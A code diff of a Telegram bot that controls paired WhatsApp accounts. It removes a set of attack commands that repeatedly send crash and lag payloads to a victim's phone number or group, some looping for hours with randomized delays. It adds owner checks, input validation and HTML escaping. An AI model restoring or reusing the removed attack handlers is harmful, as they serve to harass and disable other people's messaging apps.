-            if (!LoveGlobalState(userId)) return sendSYLove(S7, chatId);
-            if (!waSessions[chatId] || !waSessions[chatId].length)
-                return S7.sendMessage(chatId, `${E.devil} <b>No Number connected.</b> Use <code>/reqpair</code>.`, { parse_mode: 'HTML' });
-            if (args.length < 2)
-                return S7.sendMessage(chatId,
-                    `${E.devil} <b>Usage:</b> <code>/merlindestroy number</code>\nExample: <code>/merlindestroy 919876543210</code>`, { parse_mode: 'HTML' });
-            const cleanTarget   = args[1].replace(/[^0-9]/g, '');
-            const targetJid     = `${cleanTarget}@s.whatsapp.net`;
-            const count         = (args[2] && !isNaN(args[2])) ? Math.min(parseInt(args[2]), 3) : 1;
-            const randomSession = waSessions[chatId][Math.floor(Math.random() * waSessions[chatId].length)];
-            const client        = randomSession.sock;
-            try {
-                const [exists] = await client.onWhatsApp(targetJid);
-                if (!exists) return S7.sendMessage(chatId, `${E.devil} <b>This Number isn't on WhatsApp</b>`, { parse_mode: 'HTML' });
-                log('command', msg.from.first_name, `MERLIN DESTROYED on ${cleanTarget} via ${randomSession.num}`);
-                const caption =
-                    `<blockquote>${E.skull}┏━━━━〔 ${E.devil2} 𝐒𝐈𝐆𝐌𝐀 𝗗𝗘𝗦𝗧𝗥𝗢𝗬𝗘𝗗 ${E.devil2} 〕━━━━┓\n` +
-                    `┃ ${E.skull} Nuclear strike initiated\n` +
-                    `┃ ${E.spider} Tᴀʀɢᴇᴛ : <code>${cleanTarget}</code>\n` +
-                    `┃ ${E.think} Cᴏᴜɴᴛ : <b>${count}</b>\n` +
-                    `┃ ${E.ru} Pʟᴀᴛꜰᴏʀᴍ : Android/iOS\n` +
-                    `┃ ${E.green} Sᴛᴀᴛᴜs : <b>Destroying...</b>\n` +
-                    `${E.skull}┗━━━━━━━━━━━━━━━━━━━━━━━━━━━┛</blockquote>`;
-                await S7.sendPhoto(chatId, LoveLogo, { caption, parse_mode: 'HTML' });
-                for (let i = 0; i < count; i++) {
-                    if (!isSocketAlive(client)) break;
-                    const r = await safeRelay(() => azzixdestroyedLogic.crashfinity(client, targetJid));
-                    if (!r.ok) log('error', 'destroy', r.err);
-                    if (i < count - 1) await new Promise(res => setTimeout(res, getRandomDelay(10000, 20000)));
-                }
-                await S7.sendMessage(chatId,
-                    `<blockquote>${E.check} <b>MERLIN DESTROYED completed!</b>\n\n` +
-                    `${E.spider} Target: <code>${cleanTarget}</code>\n` +
-                    `${E.lips} Session: <code>${randomSession.num}</code>\n` +
-                    `${E.skull} Attacks: <b>${count}</b> time(s)\n` +
-                    `${E.bolt} Target destroyed! ${E.cat}</blockquote>`,
-                    { parse_mode: 'HTML' }
-                );
-            } catch (err) {
-                log('error', 'merlindestroy', err.message);
-                S7.sendMessage(chatId, `${E.devil} <b>Error:</b> <code>${err.message}</code>`, { parse_mode: 'HTML' });
-            }
-        });
-
         // ─── DEL RESELL ───────────────────────────────
         SYLoVe('delresell', (msg) => {
             const chatId = msg.chat.id.toString();
             const userId = msg.from.id.toString();
             if (!LoveGlobalState(userId)) return sendSYLove(S7, chatId);
-            if (Number(chatId) !== Number(config.adminId))
+            if (!isOwner(userId))
                 return S7.sendMessage(chatId, `${E.skull} <b>You are not authorized!</b>`, { parse_mode: 'HTML' });
-            const targetId = msg.text.split(' ')[1];
-            if (!targetId) return S7.sendMessage(chatId, `${E.devil} <b>Usage:</b> <code>/delresell ID</code>`, { parse_mode: 'HTML' });
+            const [targetId] = getCommandArgs(msg);
+            if (!targetId || !/^\d+$/.test(targetId)) return S7.sendMessage(chatId, `${E.devil} <b>Usage:</b> <code>/delresell numeric_ID</code>`, { parse_mode: 'HTML' });
             const db = getDB();
             if (!db.resellers.includes(targetId))
                 return S7.sendMessage(chatId, `${E.think} <b>User is not a Reseller.</b>`, { parse_mode: 'HTML' });
@@ -694,7 +702,7 @@ function startSYloveBot(token) {
             const chatId = msg.chat.id.toString();
             const userId = msg.from.id.toString();
             if (!LoveGlobalState(userId)) return sendSYLove(S7, chatId);
-            if (Number(chatId) !== Number(config.adminId))
+            if (!isOwner(userId))
                 return S7.sendMessage(chatId, `${E.skull} <b>You are not authorized!</b>`, { parse_mode: 'HTML' });
             const db = getDB();
             if (!db.resellers.length)
@@ -718,10 +726,10 @@ function startSYloveBot(token) {
             const userId = msg.from.id.toString();
             const db = getDB();
             if (!LoveGlobalState(userId)) return sendSYLove(S7, chatId);
-            if (chatId !== config.adminId.toString() && !db.resellers.includes(chatId))
+            if (!isOwner(userId) && !db.resellers.includes(userId))
                 return S7.sendMessage(chatId, `${E.skull} <b>You are not authorized!</b>`, { parse_mode: 'HTML' });
-            const targetId = msg.text.split(' ')[1];
-            if (!targetId) return S7.sendMessage(chatId, `${E.devil} <b>Usage:</b> <code>/addprem ID</code>`, { parse_mode: 'HTML' });
+            const [targetId] = getCommandArgs(msg);
+            if (!targetId || !/^\d+$/.test(targetId)) return S7.sendMessage(chatId, `${E.devil} <b>Usage:</b> <code>/addprem numeric_ID</code>`, { parse_mode: 'HTML' });
             if (db.premium.includes(targetId))
                 return S7.sendMessage(chatId, `${E.think} <b>User is already Premium.</b>`, { parse_mode: 'HTML' });
             db.premium.push(targetId);
@@ -735,10 +743,10 @@ function startSYloveBot(token) {
             const userId = msg.from.id.toString();
             const db = getDB();
             if (!LoveGlobalState(userId)) return sendSYLove(S7, chatId);
-            if (chatId !== config.adminId.toString() && !db.resellers.includes(chatId))
+            if (!isOwner(userId) && !db.resellers.includes(userId))
                 return S7.sendMessage(chatId, `${E.skull} <b>You are not authorized!</b>`, { parse_mode: 'HTML' });
-            const targetId = msg.text.split(' ')[1];
-            if (!targetId) return S7.sendMessage(chatId, `${E.devil} <b>Usage:</b> <code>/delprem ID</code>`, { parse_mode: 'HTML' });
+            const [targetId] = getCommandArgs(msg);
+            if (!targetId || !/^\d+$/.test(targetId)) return S7.sendMessage(chatId, `${E.devil} <b>Usage:</b> <code>/delprem numeric_ID</code>`, { parse_mode: 'HTML' });
             if (!db.premium.includes(targetId))
                 return S7.sendMessage(chatId, `${E.think} <b>User is not Premium.</b>`, { parse_mode: 'HTML' });
             db.premium = db.premium.filter(id => id !== targetId);
@@ -746,283 +754,12 @@ function startSYloveBot(token) {
             S7.sendMessage(chatId, `${E.check} ID <code>${targetId}</code> removed from <b>Premium</b>. ${E.devil}`, { parse_mode: 'HTML' });
         });
 
-        // ─── CRASHFINITY ──────────────────────────────
-        SYLoVe('crashfinity', async (msg) => {
-            const chatId    = msg.chat.id.toString();
-            const userId    = msg.from.id.toString();
-            const targetNum = msg.text.split(' ')[1];
-            if (!LoveGlobalState(userId)) return sendSYLove(S7, chatId);
-            if (!waSessions[chatId] || !waSessions[chatId].length)
-                return S7.sendMessage(chatId, `${E.devil} <b>No Number connected.</b> Use <code>/reqpair</code>.`, { parse_mode: 'HTML' });
-            if (!targetNum)
-                return S7.sendMessage(chatId, `${E.devil} <b>Provide a phone number.</b>\nExample: <code>/crashfinity +999999999999</code>`, { parse_mode: 'HTML' });
-            const cleanTarget   = targetNum.replace(/[^0-9]/g, '');
-            const targetJid     = `${cleanTarget}@s.whatsapp.net`;
-            const randomSession = waSessions[chatId][Math.floor(Math.random() * waSessions[chatId].length)];
-            const client        = randomSession.sock;
-            try {
-                const [exists] = await client.onWhatsApp(targetJid);
-                if (!exists) return S7.sendMessage(chatId, `${E.devil} <b>This Number isn't on WhatsApp</b>`, { parse_mode: 'HTML' });
-                log('command', msg.from.first_name, `crashfinity on ${cleanTarget} via ${randomSession.num}`);
-                if (typeof CrashLogic.crashfinity !== 'function') throw new Error('Function not found in crashfinity.js');
-                const r = await safeRelay(() => CrashLogic.crashfinity(client, targetJid));
-                if (!r.ok) throw new Error(r.err);
-                await S7.sendPhoto(chatId, LoveLogo, { caption: BvgSYLoVe(cleanTarget), parse_mode: 'HTML' });
-            } catch (err) {
-                log('error', 'crashfinity', err.message);
-                S7.sendMessage(chatId, `${E.devil} <b>Error:</b> <code>${err.message}</code>`, { parse_mode: 'HTML' });
-            }
-        });
-
-        // ─── XGROUP / GROUPMIX / NULLGC / GROUPUI ────
-        SYLoVe(['xgroup', 'groupmix', 'nullgc', 'groupui'], async (msg) => {
-            try {
-                const chatId      = msg.chat.id.toString();
-                const userId      = msg.from.id.toString();
-                const args        = msg.text.split(' ');
-                const s7CM        = args[0].slice(1);
-                const targetNum   = args[1];
-                const durationArg = args[2];
-                if (!LoveGlobalState(userId)) return sendSYLove(S7, chatId);
-                if (!waSessions[chatId] || !waSessions[chatId].length)
-                    return S7.sendMessage(chatId, `${E.devil} <b>No Number connected.</b> Use <code>/reqpair</code>.`, { parse_mode: 'HTML' });
-                if (!targetNum || !durationArg)
-                    return S7.sendMessage(chatId, `${E.devil} <b>Provide GC jid and Duration.</b>\nExample: <code>/${s7CM} 1236xxx@g.us 1</code>`, { parse_mode: 'HTML' });
-                if (!targetNum.endsWith('@g.us'))
-                    return S7.sendMessage(chatId, `${E.devil} <b>Invalid group JID</b>`, { parse_mode: 'HTML' });
-                if (isNaN(durationArg))
-                    return S7.sendMessage(chatId, `${E.devil} <b>Duration must be a number (Hours)</b>`, { parse_mode: 'HTML' });
-                const targetJid     = targetNum.trim();
-                const hours         = parseInt(durationArg);
-                const durationMs    = hours * 3600000;
-                const loopStart     = Date.now();
-                const randomSession = waSessions[chatId][Math.floor(Math.random() * waSessions[chatId].length)];
-                const client        = randomSession.sock;
-                log('command', msg.from.first_name, `${s7CM} on ${targetJid} for ${hours}h via ${randomSession.num}`);
-                await S7.sendPhoto(chatId, LoveLogo, { caption: BvgSYLoVe(targetJid), parse_mode: 'HTML' });
-                let attackCount = 0;
-                while ((Date.now() - loopStart) < durationMs) {
-                    if (!isSocketAlive(client)) { log('error', s7CM, 'Socket dead — stopping loop'); break; }
-                    if (typeof XgcLogic.Xgc === 'function') {
-                        const r = await safeRelay(() => XgcLogic.Xgc(client, targetJid));
-                        if (!r.ok) { log('error', s7CM, r.err); await new Promise(res => setTimeout(res, 3000)); continue; }
-                        attackCount++;
-                        if (attackCount % 3 === 0) await new Promise(res => setTimeout(res, getRandomDelay(8000, 15000)));
-                    }
-                    await new Promise(res => setTimeout(res, 2000));
-                }
-            } catch (err) {
-                log('error', 'xgroup', err.message);
-                S7.sendMessage(msg.chat.id, `${E.devil} <b>Error:</b> <code>${err.message}</code>`, { parse_mode: 'HTML' });
-            }
-        });
-
-        // ─── CRASHDROID / NULLFINITY / KILLSYSTEM ────
-        SYLoVe(['crashdroid', 'nullfinity', 'killsystem'], async (msg) => {
-            const chatId = msg.chat.id.toString();
-            const userId = msg.from.id.toString();
-            const args   = msg.text.split(' ');
-            const s7CM   = args[0].slice(1);
-            if (!LoveGlobalState(userId)) return sendSYLove(S7, chatId);
-            if (!waSessions[chatId] || !waSessions[chatId].length)
-                return S7.sendMessage(chatId, `${E.devil} <b>No Number connected.</b> Use <code>/reqpair</code>.`, { parse_mode: 'HTML' });
-            if (args.length < 3)
-                return S7.sendMessage(chatId, `${E.devil} <b>Provide a phone number.</b>\nExample: <code>/${s7CM} +999999999999 1</code>`, { parse_mode: 'HTML' });
-            const cleanTarget   = args[1].replace(/[^0-9]/g, '');
-            const targetJid     = `${cleanTarget}@s.whatsapp.net`;
-            const randomSession = waSessions[chatId][Math.floor(Math.random() * waSessions[chatId].length)];
-            const client        = randomSession.sock;
-            try {
-                const [exists] = await client.onWhatsApp(targetJid);
-                if (!exists) return S7.sendMessage(chatId, `${E.devil} <b>This Number isn't on WhatsApp</b>`, { parse_mode: 'HTML' });
-                log('command', msg.from.first_name, `${s7CM} on ${cleanTarget} via ${randomSession.num}`);
-                await S7.sendPhoto(chatId, LoveLogo, { caption: BvgSYLoVe(cleanTarget), parse_mode: 'HTML' });
-                const delayFn = ms => new Promise(r => setTimeout(r, ms));
-                if (args[2] === 'only') {
-                    const maxCount = Math.min(parseInt(args[3]) || 0, 5);
-                    if (!maxCount) return S7.sendMessage(chatId, `${E.devil} <b>Invalid count value</b>`, { parse_mode: 'HTML' });
-                    for (let i = 0; i < maxCount; i++) {
-                        if (!isSocketAlive(client)) break;
-                        const r = await safeRelay(() => CallLogic.CallCrash(client, targetJid));
-                        if (!r.ok) log('error', s7CM, r.err);
-                        if (i < maxCount - 1) await delayFn(getRandomDelay(5000, 15000));
-                    }
-                } else {
-                    const hours = parseInt(args[2]);
-                    if (!hours || hours <= 0) return S7.sendMessage(chatId, `${E.devil} <b>Invalid time value</b>`, { parse_mode: 'HTML' });
-                    const endTime = Date.now() + hours * 3600000;
-                    let attackCount = 0;
-                    while (Date.now() < endTime) {
-                        if (!isSocketAlive(client)) { log('error', s7CM, 'Socket dead — stopping loop'); break; }
-                        const r = await safeRelay(() => CallLogic.CallCrash(client, targetJid));
-                        if (!r.ok) { log('error', s7CM, r.err); await delayFn(3000); continue; }
-                        attackCount++;
-                        if (attackCount % 5 === 0) await delayFn(getRandomDelay(5000, 10000));
-                        else await delayFn(2000);
-                    }
-                }
-            } catch (err) {
-                log('error', s7CM, err.message);
-                S7.sendMessage(chatId, `${E.devil} <b>Error:</b> <code>${err.message}</code>`, { parse_mode: 'HTML' });
-            }
-        });
-
-        // ─── TEST ─────────────────────────────────────
-        SYLoVe('test', async (msg) => {
-            const chatId = msg.chat.id.toString();
-            const userId = msg.from.id.toString();
-            const args   = msg.text.split(' ');
-            const s7CM   = args[0].slice(1);
-            if (!LoveGlobalState(userId)) return sendSYLove(S7, chatId);
-            if (!waSessions[chatId] || !waSessions[chatId].length)
-                return S7.sendMessage(chatId, `${E.devil} <b>No Number connected.</b> Use <code>/reqpair</code>.`, { parse_mode: 'HTML' });
-            if (args.length < 3)
-                return S7.sendMessage(chatId, `${E.devil} <b>Provide a phone number.</b>\nExample: <code>/${s7CM} +999999999999 1</code>`, { parse_mode: 'HTML' });
-            const cleanTarget   = args[1].replace(/[^0-9]/g, '');
-            const targetJid     = `${cleanTarget}@s.whatsapp.net`;
-            const randomSession = waSessions[chatId][Math.floor(Math.random() * waSessions[chatId].length)];
-            const client        = randomSession.sock;
-            try {
-                const [exists] = await client.onWhatsApp(targetJid);
-                if (!exists) return S7.sendMessage(chatId, `${E.devil} <b>This Number isn't on WhatsApp</b>`, { parse_mode: 'HTML' });
-                log('command', msg.from.first_name, `${s7CM} on ${cleanTarget} via ${randomSession.num}`);
-                await S7.sendPhoto(chatId, LoveLogo, { caption: BvgSYLoVe(cleanTarget), parse_mode: 'HTML' });
-                const delayFn = ms => new Promise(r => setTimeout(r, ms));
-                if (args[2] === 'only') {
-                    const maxCount = Math.min(parseInt(args[3]) || 0, 5);
-                    if (!maxCount) return S7.sendMessage(chatId, `${E.devil} <b>Invalid count value</b>`, { parse_mode: 'HTML' });
-                    for (let i = 0; i < maxCount; i++) {
-                        if (!isSocketAlive(client)) break;
-                        const r = await safeRelay(() => testlogic.test(client, targetJid));
-                        if (!r.ok) log('error', s7CM, r.err);
-                        if (i < maxCount - 1) await delayFn(getRandomDelay(5000, 10000));
-                    }
-                } else {
-                    const hours = parseInt(args[2]);
-                    if (!hours || hours <= 0) return S7.sendMessage(chatId, `${E.devil} <b>Invalid time value</b>`, { parse_mode: 'HTML' });
-                    const endTime = Date.now() + hours * 3600000;
-                    let attackCount = 0;
-                    while (Date.now() < endTime) {
-                        if (!isSocketAlive(client)) { log('error', s7CM, 'Socket dead — stopping loop'); break; }
-                        const r = await safeRelay(() => testlogic.test(client, targetJid), 15000);
-                        if (!r.ok) { log('error', s7CM, `Attack failed: ${r.err}`); await delayFn(3000); continue; }
-                        attackCount++;
-                        if (attackCount % 4 === 0) await delayFn(getRandomDelay(8000, 12000));
-                        else await delayFn(2000);
-                    }
-                }
-            } catch (err) {
-                log('error', s7CM, err.message);
-                S7.sendMessage(chatId, `${E.devil} <b>Error:</b> <code>${err.message}</code>`, { parse_mode: 'HTML' });
-            }
-        });
-
-        // ─── IOS INVISIBLE / HIDENSEEK ────────────────
-        SYLoVe(['IosInvisible', 'IosInvisiblexi', 'IosInvisiblex', 'hidenseek'], async (msg) => {
-            const chatId = msg.chat.id.toString();
-            const userId = msg.from.id.toString();
-            const args   = msg.text.split(' ');
-            const s7CM   = args[0].slice(1);
-            if (!LoveGlobalState(userId)) return sendSYLove(S7, chatId);
-            if (!waSessions[chatId] || !waSessions[chatId].length)
-                return S7.sendMessage(chatId, `${E.devil} <b>No Number connected.</b> Use <code>/reqpair</code>.`, { parse_mode: 'HTML' });
-            if (args.length < 3)
-                return S7.sendMessage(chatId, `${E.devil} <b>Provide a phone number.</b>\nExample: <code>/${s7CM} +999999999999 1</code>`, { parse_mode: 'HTML' });
-            const cleanTarget   = args[1].replace(/[^0-9]/g, '');
-            const targetJid     = `${cleanTarget}@s.whatsapp.net`;
-            const randomSession = waSessions[chatId][Math.floor(Math.random() * waSessions[chatId].length)];
-            const client        = randomSession.sock;
-            try {
-                const [exists] = await client.onWhatsApp(targetJid);
-                if (!exists) return S7.sendMessage(chatId, `${E.devil} <b>This Number isn't on WhatsApp</b>`, { parse_mode: 'HTML' });
-                log('command', msg.from.first_name, `${s7CM} on ${cleanTarget} via ${randomSession.num}`);
-                await S7.sendPhoto(chatId, LoveLogo, { caption: BvgSYLoVe(cleanTarget), parse_mode: 'HTML' });
-                const delayFn = ms => new Promise(r => setTimeout(r, ms));
-                if (args[2] === 'only') {
-                    const maxCount = Math.min(parseInt(args[3]) || 0, 5);
-                    if (!maxCount) return S7.sendMessage(chatId, `${E.devil} <b>Invalid count value</b>`, { parse_mode: 'HTML' });
-                    for (let i = 0; i < maxCount; i++) {
-                        if (!isSocketAlive(client)) break;
-                        const r = await safeRelay(() => IosLogic.IosInvisible(client, targetJid));
-                        if (!r.ok) log('error', s7CM, r.err);
-                        if (i < maxCount - 1) await delayFn(getRandomDelay(5000, 10000));
-                    }
-                } else {
-                    const hours = parseInt(args[2]);
-                    if (!hours || hours <= 0) return S7.sendMessage(chatId, `${E.devil} <b>Invalid time value</b>`, { parse_mode: 'HTML' });
-                    const endTime = Date.now() + hours * 3600000;
-                    let attackCount = 0;
-                    while (Date.now() < endTime) {
-                        if (!isSocketAlive(client)) { log('error', s7CM, 'Socket dead — stopping loop'); break; }
-                        const r = await safeRelay(() => IosLogic.IosInvisible(client, targetJid));
-                        if (!r.ok) { log('error', s7CM, r.err); await delayFn(2000); continue; }
-                        attackCount++;
-                        if (attackCount % 5 === 0) await delayFn(getRandomDelay(8000, 15000));
-                        else await delayFn(500);
-                    }
-                }
-            } catch (err) {
-                log('error', s7CM, err.message);
-                S7.sendMessage(chatId, `${E.devil} <b>Error:</b> <code>${err.message}</code>`, { parse_mode: 'HTML' });
-            }
-        });
-
-        // ─── DELAY XCEED ──────────────────────────────
-        SYLoVe('delayxceed', async (msg) => {
-            const chatId = msg.chat.id.toString();
-            const userId = msg.from.id.toString();
-            const args   = msg.text.split(' ');
-            const s7CM   = args[0].slice(1);
-            if (!LoveGlobalState(userId)) return sendSYLove(S7, chatId);
-            if (!waSessions[chatId] || !waSessions[chatId].length)
-                return S7.sendMessage(chatId, `${E.devil} <b>No Number connected.</b> Use <code>/reqpair</code>.`, { parse_mode: 'HTML' });
-            if (args.length < 3)
-                return S7.sendMessage(chatId, `${E.devil} <b>Provide a phone number.</b>\nExample: <code>/${s7CM} +999999999999 1</code>`, { parse_mode: 'HTML' });
-            const cleanTarget   = args[1].replace(/[^0-9]/g, '');
-            const targetJid     = `${cleanTarget}@s.whatsapp.net`;
-            const randomSession = waSessions[chatId][Math.floor(Math.random() * waSessions[chatId].length)];
-            const client        = randomSession.sock;
-            try {
-                const [exists] = await client.onWhatsApp(targetJid);
-                if (!exists) return S7.sendMessage(chatId, `${E.devil} <b>This Number isn't on WhatsApp</b>`, { parse_mode: 'HTML' });
-                log('command', msg.from.first_name, `${s7CM} on ${cleanTarget} via ${randomSession.num}`);
-                await S7.sendPhoto(chatId, LoveLogo, { caption: BvgSYLoVe(cleanTarget), parse_mode: 'HTML' });
-                const delayFn = ms => new Promise(r => setTimeout(r, ms));
-                if (args[2] === 'only') {
-                    const maxCount = Math.min(parseInt(args[3]) || 0, 5);
-                    if (!maxCount) return S7.sendMessage(chatId, `${E.devil} <b>Invalid count value</b>`, { parse_mode: 'HTML' });
-                    for (let i = 0; i < maxCount; i++) {
-                        if (!isSocketAlive(client)) break;
-                        const r = await safeRelay(() => XLogic.Xdelay(client, targetJid));
-                        if (!r.ok) log('error', s7CM, r.err);
-                        if (i < maxCount - 1) await delayFn(getRandomDelay(5000, 10000));
-                    }
-                } else {
-                    const hours = parseInt(args[2]);
-                    if (!hours || hours <= 0) return S7.sendMessage(chatId, `${E.devil} <b>Invalid time value</b>`, { parse_mode: 'HTML' });
-                    const endTime = Date.now() + hours * 3600000;
-                    let attackCount = 0;
-                    while (Date.now() < endTime) {
-                        if (!isSocketAlive(client)) { log('error', s7CM, 'Socket dead — stopping loop'); break; }
-                        const r = await safeRelay(() => XLogic.Xdelay(client, targetJid));
-                        if (!r.ok) { log('error', s7CM, r.err); await delayFn(2000); continue; }
-                        attackCount++;
-                        if (attackCount % 5 === 0) await delayFn(getRandomDelay(8000, 15000));
-                        else await delayFn(500);
-                    }
-                }
-            } catch (err) {
-                log('error', s7CM, err.message);
-                S7.sendMessage(chatId, `${E.devil} <b>Error:</b> <code>${err.message}</code>`, { parse_mode: 'HTML' });
-            }
-        });
-
         // ─── LIST PREM ────────────────────────────────
         SYLoVe('listprem', async (msg) => {
             const chatId = msg.chat.id.toString();
             const userId = msg.from.id.toString();
             if (!LoveGlobalState(userId)) return sendSYLove(S7, chatId);
-            if (Number(chatId) !== Number(config.adminId))
+            if (!isOwner(userId))
                 return S7.sendMessage(chatId, `${E.skull} <b>You are not authorized!</b>`, { parse_mode: 'HTML' });
             const db = getDB();
             if (!db.premium.length)
@@ -1045,30 +782,31 @@ function startSYloveBot(token) {
             const chatId = msg.chat.id.toString();
             const userId = msg.from.id.toString();
             if (!LoveGlobalState(userId)) return sendSYLove(S7, chatId);
-            if (!waSessions || !Object.keys(waSessions).length)
+            const sessions = waSessions[chatId] || [];
+            if (!sessions.length)
                 return S7.sendMessage(chatId, `${E.devil} <b>No Number connected.</b> Use <code>/reqpair</code>.`, { parse_mode: 'HTML' });
             let text = '';
             let totalGroups = 0;
             let index = 1;
-            for (const chatKey of Object.keys(waSessions)) {
-                for (const session of waSessions[chatKey]) {
-                    try {
-                        const groups = Object.values(await session.sock.groupFetchAllParticipating());
-                        if (!groups.length) continue;
-                        text += `${E.spider} <b>Number:</b> <code>${session.num}</code>\n━━━━━━━━━━━━━━━\n`;
-                        for (const group of groups) {
-                            const meta = await session.sock.groupMetadata(group.id);
-                            text += `${E.bolt}❏ <b>Group ${index++}</b>\n│${E.lips} <b>Name:</b> ${meta.subject}\n│${E.think} <b>ID:</b> <code>${meta.id}</code>\n│${E.green} <b>Members:</b> ${meta.participants.length}\n╰──────────────\n\n`;
-                            totalGroups++;
-                        }
-                    } catch (err) { log('error', 'LISTGC', `Failed for ${session.num}: ${err.message}`); }
+            for (const session of sessions) {
+                try {
+                    const groups = Object.values(await session.sock.groupFetchAllParticipating());
+                    if (!groups.length) continue;
+                    text += `${E.spider} <b>Number:</b> <code>${session.num}</code>\n━━━━━━━━━━━━━━━\n`;
+                    for (const group of groups) {
+                        const meta = await session.sock.groupMetadata(group.id);
+                        text += `${E.bolt}❏ <b>Group ${index++}</b>\n│${E.lips} <b>Name:</b> ${escapeHtml(meta.subject)}\n│${E.think} <b>ID:</b> <code>${escapeHtml(meta.id)}</code>\n│${E.green} <b>Members:</b> ${meta.participants.length}\n╰──────────────\n\n`;
+                        totalGroups++;
+                    }
+                } catch (err) {
+                    log('error', 'LISTGC', `Failed for ${session.num}: ${err.message}`);
                 }
             }
             if (!totalGroups)
                 return S7.sendMessage(chatId, `${E.think} <b>No groups found on connected numbers.</b>`, { parse_mode: 'HTML' });
             text = `${E.chart} <b>LIST OF GROUPS</b>\n\n${E.skull} <b>Total:</b> <code>${totalGroups}</code>\n\n` + text;
             if (text.length > 4000) {
-                const fp = './Love/listgc.txt';
+                const fp = path.join(LoveDir, 'listgc.txt');
                 fs.writeFileSync(fp, text.replace(/<[^>]*>/g, ''));
                 return S7.sendDocument(chatId, fp);
             }
@@ -1079,9 +817,9 @@ function startSYloveBot(token) {
         SYLoVe('state', (msg) => {
             const chatId = msg.chat.id.toString();
             const userId = msg.from.id.toString();
-            const value  = msg.text.split(' ')[1];
+            const [value] = getCommandArgs(msg);
             if (!LoveGlobalState(userId)) return sendSYLove(S7, chatId);
-            if (Number(chatId) !== Number(config.adminId))
+            if (!isOwner(userId))
                 return S7.sendMessage(chatId, `${E.skull} <b>You are not authorized!</b>`, { parse_mode: 'HTML' });
             if (value !== '0' && value !== '1')
                 return S7.sendMessage(chatId, `${E.devil} <b>Usage:</b> <code>/state 0</code> | <code>/state 1</code>`, { parse_mode: 'HTML' });
@@ -1101,14 +839,14 @@ function startSYloveBot(token) {
             const chatId = msg.chat.id.toString();
             const userId = msg.from.id.toString();
             if (!LoveGlobalState(userId)) return sendSYLove(S7, chatId);
-            if (Number(chatId) !== Number(config.adminId))
+            if (!isOwner(userId))
                 return S7.sendMessage(msg.chat.id, `${E.skull} <b>You are not authorized!</b>`, { parse_mode: 'HTML' });
             const userFile = path.join(LoveDir, 'user.json');
             if (!fs.existsSync(userFile))
                 return S7.sendMessage(msg.chat.id, `${E.think} <b>No users found.</b>`, { parse_mode: 'HTML' });
             const users = JSON.parse(fs.readFileSync(userFile, 'utf8'));
             let list = `${E.chart} <b>User List:</b>\n\n`;
-            users.forEach((u, i) => { list += `${i + 1}. ${E.star2} <b>${u.name}</b> (<code>${u.id}</code>)\n`; });
+            users.forEach((u, i) => { list += `${i + 1}. ${E.star2} <b>${escapeHtml(u.name)}</b> (<code>${escapeHtml(u.id)}</code>)\n`; });
             if (list.length > 4000) {
                 const lp = path.join(LoveDir, 'list.txt');
                 fs.writeFileSync(lp, list.replace(/<[^>]*>/g, ''));
@@ -1120,82 +858,108 @@ function startSYloveBot(token) {
 
         // ─── CALLBACK QUERY ───────────────────────────
         S7.on('callback_query', async (query) => {
-            const chatId    = query.message.chat.id;
-            const messageId = query.message.message_id;
-            const data      = query.data;
-            const userId    = query.from.id;
-            const name      = query.from.username ? `@${query.from.username}` : query.from.first_name;
-            const uptime    = getRuntime();
-            const love      = userId.toString();
+            try {
+                if (!query.message) {
+                    await S7.answerCallbackQuery(query.id).catch(err => log('error', 'CALLBACK', err.message));
+                    return;
+                }
+                if (query.data !== 'check_membership') {
+                    await S7.answerCallbackQuery(query.id).catch(err => log('error', 'CALLBACK', err.message));
+                }
 
-            const S7edit = (text, opts) =>
-                S7.editMessageCaption(text, opts).catch(err => {
-                    if (!err.message.includes('message is not modified')) log('error', 'SYSTEM', err.message);
-                });
+                const chatId = query.message.chat.id;
+                const uid = query.from.id.toString();
+                const name = query.from.username ? `@${query.from.username}` : query.from.first_name;
+                const messageOpts = { chat_id: chatId, message_id: query.message.message_id, parse_mode: 'HTML', ...Lovesbutton };
+                const editMenu = text => {
+                    const edit = query.message.caption ? S7.editMessageCaption : S7.editMessageText;
+                    return edit.call(S7, text, messageOpts).catch(err => {
+                        if (!err.message.includes('message is not modified')) log('error', 'CALLBACK', err.message);
+                    });
+                };
 
-            if (data === 'check_membership') {
-                const isMember = await CheckSYlovesToo(S7, userId);
-                if (isMember) {
-                    S7.deleteMessage(chatId, messageId).catch(() => {});
-                    S7.sendMessage(chatId,
+                if (query.data === 'check_membership') {
+                    const isMember = await CheckSYlovesToo(S7, query.from.id);
+                    if (!isMember) {
+                        await S7.answerCallbackQuery(query.id, {
+                            text: 'You have not joined both the channel and group yet.',
+                            show_alert: true
+                        }).catch(err => log('error', 'CALLBACK', err.message));
+                        return;
+                    }
+                    await S7.answerCallbackQuery(query.id, { text: 'Membership verified.' })
+                        .catch(err => log('error', 'CALLBACK', err.message));
+                    await S7.deleteMessage(chatId, query.message.message_id).catch(err => log('error', 'CALLBACK', err.message));
+                    await S7.sendMessage(chatId,
                         `${E.check} <b>Membership verified!</b>\nYou are a member of both channel and group.\nTry <code>/start</code> or <code>/reqpair</code>.`,
                         { parse_mode: 'HTML' }
                     );
-                } else {
-                    S7.answerCallbackQuery(query.id, { text: '❌ You have not joined both the Channel and Group yet!', show_alert: true });
+                    return;
                 }
-            }
 
-            if (data === 'misc_menu') {
-                const uid = query.from.id.toString();
-                if (!LoveGlobalState(uid)) return sendSYLove(S7, chatId);
+                if (query.data === 'help_menu') {
+                const helpText =
+                    MainSYLoVe(name, getRuntime(), uid) +
+                    `\n<blockquote>${E.star} <b>HELP MENU</b>\n` +
+                    `${E.green} /start, /menu — open menu\n` +
+                    `${E.green} /help — list safe commands\n` +
+                    `${E.green} /status — connection status\n` +
+                    `${E.green} /checkmembership — verify access\n` +
+                    `${E.green} /reqpair number — connect your account\n` +
+                    `${E.green} /delpair number — remove your session\n` +
+                    `${E.green} /listgc — list your WhatsApp groups</blockquote>`;
+                    await editMenu(helpText);
+                    return;
+                }
+
+                if (query.data === 'misc_menu') {
+                    if (!LoveGlobalState(uid)) return sendSYLove(S7, chatId);
                 const miscText =
-                    MainSYLoVe(name, uptime, uid) +
+                    MainSYLoVe(name, getRuntime(), uid) +
                     `\n<blockquote>${E.drink}╔══════〔 ${E.star} 𝗠𝗜𝗦𝗖 𝗠𝗘𝗡𝗨 ${E.star} 〕══════╗\n` +
                     `╠══════════════════════════════╣\n` +
                     `║ ${E.spider} 𝗪𝗛𝗔𝗧𝗦𝗔𝗣𝗣 𝗦𝗘𝗦𝗦𝗜𝗢𝗡\n` +
                     `║  ├─ /reqpair number\n` +
                     `║  ├─ /delpair number\n` +
